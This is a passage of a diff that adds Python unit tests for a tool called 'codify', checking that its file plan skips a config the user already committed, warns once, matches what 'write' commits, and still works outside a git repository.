+        (self.root / self.CONFIG).write_text("// mine\n")
+        git(self.root, "add", "-A")
+        git(self.root, "commit", "-q", "-m", "mine")
+        plan = codify.plan(self.root, RUN)
+        self.assertNotIn(self.CONFIG, [f["dst"] for f in plan["files"]])                        # what the human reads is what the commit will hold
+        self.assertIn("tests/e2e/deep-qa/specs/checkout.spec.ts", [f["dst"] for f in plan["files"]])
+        (warning,) = [w for w in plan["warnings"] if self.CONFIG in w]
+        self.assertIn("describes an earlier run", warning)
+        self.assertEqual(self.main("plan", "--run", RUN), 0, self.err)
+        shown = json.loads(self.out)
+        self.assertEqual([f["dst"] for f in shown["files"]], [f["dst"] for f in plan["files"]])
+        self.assertEqual(self.main("write", "--run", RUN, "--yes"), 0, self.err)
+        self.assertEqual(sorted(f["dst"] for f in plan["files"]), self.committed_new(plan))
+        self.assertEqual(self.err.count("already in the project"), 1)                            # printed once, with the plan: write does not print it a second time
+
+    def committed_new(self, plan):
+        return sorted(f for f in self.committed() if f in {p["dst"] for p in plan["files"]})
+
+    def test_a_project_that_is_not_a_repository_still_gets_a_plan(self):
+        with mock.patch.object(codify, "_tracked", side_effect=codify.Exit(4, "not a git repository")):
+            plan = codify.plan(self.root, RUN)
+        self.assertIn(self.CONFIG, [f["dst"] for f in plan["files"]])
 
     def test_a_pulled_run_gets_its_config_and_not_one_byte_is_written_into_the_copy(self):
         pulled = self.root / ".deep-qa/remote" / LEASE / "runs" / (RUN + ".2")
